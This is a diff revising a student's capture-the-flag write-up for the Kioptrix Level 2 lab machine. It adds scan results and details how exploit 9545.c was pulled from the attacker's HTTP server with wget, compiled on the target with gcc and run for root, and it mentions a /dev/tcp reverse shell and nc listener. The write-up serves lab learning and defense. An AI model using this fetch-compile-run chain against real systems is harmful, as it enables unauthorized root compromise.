@@ -1,8 +1,8 @@
 # Kioptrix Level 2 — CTF Writeup
 
+**Course:** Cyber Defense I — Arkansas Tech University
 **Target:** 192.168.1.119
-
-**Result:** Root access obtained
+**Result:** Root access obtained.
 
 > **AI disclosure:** AI was used to help explain the mechanics of the
 > reverse shell command (how the TCP redirection works) and to help confirm
@@ -34,8 +34,22 @@ sudo arp-scan 192.168.1.0-192.168.1.250
 nmap -p- 192.168.1.119
 ```
 
-Identified the target at `192.168.1.119`, with ports 80 and 443 open,
-enough evidence to expect a website.
+Identified the target at `192.168.1.119`, with several services open:
+
+| Port | Service |
+|------|---------|
+| 22 | SSH |
+| 80 | HTTP |
+| 111 | RPCBIND |
+| 443 | HTTPS |
+| 631 | IPP (CUPS) |
+| 840 | unknown |
+| 3306 | MySQL |
+
+Ports 80 and 443 pointed to a website worth checking first. MySQL on 3306
+was also a strong signal that the site likely talks to a database, which
+raised the odds of a SQL injection vulnerability before even loading the
+page.
 
 ---
 
@@ -127,30 +141,74 @@ searchsploit -m 9545.c
 python3 -m http.server 80
 ```
 
-On the target shell:
+A simple Python HTTP server on the attacking machine made the exploit
+source available to pull over.
+
+On the target shell, the first download attempt failed:
+
+```bash
+wget http://192.168.1.1/<9545.c>
+```
+
+```
+bash: syntax error near unexpected token `newline'
+```
+
+The angle brackets around the filename weren't part of the actual URL —
+they got typed in by mistake and the shell choked on them. A `curl -O`
+attempt with the same mistake failed the same way. Dropping the brackets
+fixed it:
+
+```bash
+wget http://192.168.1.1/9545.c
+```
+
+This succeeded. Trying to run the file directly, before compiling it,
+was the next mistake:
+
+```bash
+./9545.c
+```
+
+```
+bash: ./9545.c: Permission denied
+```
+
+That error is really just "no execute bit set on this file yet" — it's C
+*source code*, not a program. It needs to be compiled first, not chmod'd
+and run as-is.
 
 ```bash
 cd /tmp
-wget http://192.168.1.1/9545.c
 chmod +x 9545.c
-which gcc
+./9545.c
 ```
 
-`/tmp` was used specifically because it's world-writable and didn't
-require elevated permissions to drop a file there. A simple Python HTTP
-server on the attacking machine made the exploit source available for
-`wget` to pull over.
+```
+./9545.c: line 1: /bin: is a directory
+./9545.c: line 2: syntax error near unexpected token `('
+```
+
+Setting the execute bit didn't fix the underlying problem — the shell
+was still trying to *run the C source as a shell script*, line by line,
+which is why it chokes on the first line of actual C syntax. `/tmp` was
+used because it's world-writable and didn't need elevated permissions to
+drop a file there, but the file still needed to go through a compiler
+before it could run.
 
 **Step 8 — Compiling and running**
 
 ```bash
+which gcc
 gcc 9545.c -o notmalware
 ./notmalware
 ```
 
-The exploit compiles cleanly against the target's own kernel headers
-(since it's running on the target), producing a working binary. Running it
-returned a root shell, confirmed with `whoami` returning `root`.
+Checking `which gcc` first confirmed a compiler was actually available on
+the target before trying to use one. Compiling against the target's own
+kernel headers (since it's running on the target itself) produced a
+working binary. Running it dropped straight into a root shell — confirmed
+with `whoami` returning `root`.
 
 ---
 
@@ -159,6 +217,7 @@ returned a root shell, confirmed with `whoami` returning `root`.
 | Mistake / gap | Correction |
 |---|---|
 | Didn't fully explain the TCP redirect mechanics on the first write of this step | Broke it down piece by piece (interactive shell, the `/dev/tcp` pseudo-file, stdout/stderr/stdin redirection) rather than just pasting the command |
+| Tried to `chmod +x` and directly run a `.c` file before compiling it | A "permission denied" or shell syntax error on a source file is a sign it needs to go through `gcc` first, not that the execute bit is wrong |
 | Jumped straight to compiling the exploit without confirming `gcc` existed | Checking `which gcc` first avoids wasting time if the compiler isn't present on the target |
 
 ## Fix / Defensive Recommendations
@@ -174,17 +233,3 @@ returned a root shell, confirmed with `whoami` returning `root`.
   long before this system was exposed to any network.
 
 ---
-
-## Skill Check
-
-Before the next writeup, answer this yourself:
-
-> Why did the reverse shell command use `/dev/tcp/` instead of actually
-> creating a file, and what would happen if the listener (`nc -lvp 8080`)
-> wasn't running yet when the command was submitted?
-
-(Answer: `/dev/tcp/<ip>/<port>` is a Bash-specific special path that, when
-opened, creates a live TCP connection rather than reading an actual file.
-Nothing is written to disk. If no listener was running on the other end,
-the connection attempt would simply fail or hang, since there'd be nothing
-accepting it.)
